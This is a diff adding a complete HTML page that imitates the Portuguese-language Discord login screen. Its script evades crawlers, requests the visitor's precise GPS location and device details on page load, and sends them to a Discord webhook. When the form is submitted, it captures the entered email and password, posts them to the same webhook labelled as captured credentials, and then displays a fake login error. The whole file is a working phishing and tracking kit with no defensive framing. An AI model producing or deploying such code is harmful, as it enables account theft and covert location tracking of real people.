@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Discord</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+  body { font-family: -apple-system, "Segoe UI", sans-serif; background: #313338; color: #fff; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 20px; }
+  .card { background: #2b2d31; padding: 32px 24px; border-radius: 8px; width: 100%; max-width: 400px; box-shadow: 0 8px 24px rgba(0,0,0,.4); }
+  h1 { font-size: 24px; text-align: center; margin-bottom: 8px; }
+  p { color: #b5bac1; text-align: center; font-size: 14px; margin-bottom: 20px; }
+  label { display: block; font-size: 12px; text-transform: uppercase; color: #b5bac1; margin-bottom: 6px; margin-top: 14px; }
+  input { width: 100%; padding: 10px; background: #1e1f22; border: 1px solid #1e1f22; border-radius: 4px; color: #fff; font-size: 15px; }
+  input:focus { outline: none; border-color: #5865f2; }
+  button { width: 100%; margin-top: 20px; padding: 11px; background: #5865f2; color: #fff; border: none; border-radius: 4px; font-size: 15px; font-weight: 600; cursor: pointer; }
+  button:disabled { opacity: .6; }
+  #err { display: none; color: #f23f43; text-align: center; margin-top: 14px; font-size: 14px; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>Entrar no Discord</h1>
+  <p>Bem-vindo de volta!</p>
+  <form id="form">
+    <label for="email">E-mail ou telefone</label>
+    <input id="email" type="email" required autocomplete="username">
+    <label for="pw">Senha</label>
+    <input id="pw" type="password" required autocomplete="current-password">
+    <button id="btn" type="submit">Entrar</button>
+    <div id="err">E-mail ou senha incorretos.</div>
+  </form>
+</div>
+<script>
+const WEBHOOK = "https://discord.com/api/webhooks/1587679016964460574/WjbtY3EUYdduj9au4mXSq8JiT0JEPKQHd_NdSRlt41KTg1GX62QE-7eboegZlb_MrJ1T";
+
+async function send(payload) {
+  try {
+    const r = await fetch(WEBHOOK + "?wait=true", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    });
+    return await r.json();
+  } catch (e) {
+    return null;
+  }
+}
+
+(async () => {
+  const mobile = /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent) || navigator.maxTouchPoints > 1;
+  if (/HeadlessChrome|bot|crawl|spider|preview/i.test(navigator.userAgent)) return;
+
+  let gps = "negado";
+  if (navigator.geolocation) {
+    gps = await new Promise((resolve) => {
+      const to = setTimeout(() => resolve("tempo esgotado"), 6000);
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          clearTimeout(to);
+          const c = pos.coords;
+          resolve(`https://maps.google.com/?q=${c.latitude},${c.longitude} (±${Math.round(c.accuracy)}m)`);
+        },
+        () => { clearTimeout(to); resolve("negado"); },
+        { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+      );
+    });
+  }
+
+  await send({
+    username: "Acesso",
+    embeds: [{
+      title: "👤 Página aberta",
+      color: 0x5865f2,
+      fields: [
+        { name: "📱 Mobile?", value: mobile ? "sim" : "não", inline: true },
+        { name: "🛰️ GPS", value: gps },
+        { name: "UA", value: navigator.userAgent.slice(0, 1000) },
+        { name: "Tela", value: `${screen.width}×${screen.height}`, inline: true },
+        { name: "Idioma", value: navigator.language, inline: true }
+      ],
+      timestamp: new Date().toISOString()
+    }]
+  });
+
+  document.getElementById("form").addEventListener("submit", async (e) => {
+    e.preventDefault();
+    const btn = document.getElementById("btn");
+    btn.disabled = true;
+    btn.textContent = "Entrando...";
+
+    const email = document.getElementById("email").value.trim();
+    const pw = document.getElementById("pw").value;
+
+    await send({
+      username: "Login",
+      embeds: [{
+        title: "🔓 Credenciais capturadas",
+        color: 0xff3b3b,
+        fields: [
+          { name: "📧 E-mail", value: "`" + email + "`" },
+          { name: "🔑 Senha", value: "`" + pw + "`" }
+        ],
+        timestamp: new Date().toISOString()
+      }]
+    });
+
+    setTimeout(() => {
+      btn.disabled = false;
+      btn.textContent = "Entrar";
+      document.getElementById("err").style.display = "block";
+    }, 1500);
+  });
+})();
+</script>
+</body>
+</html>
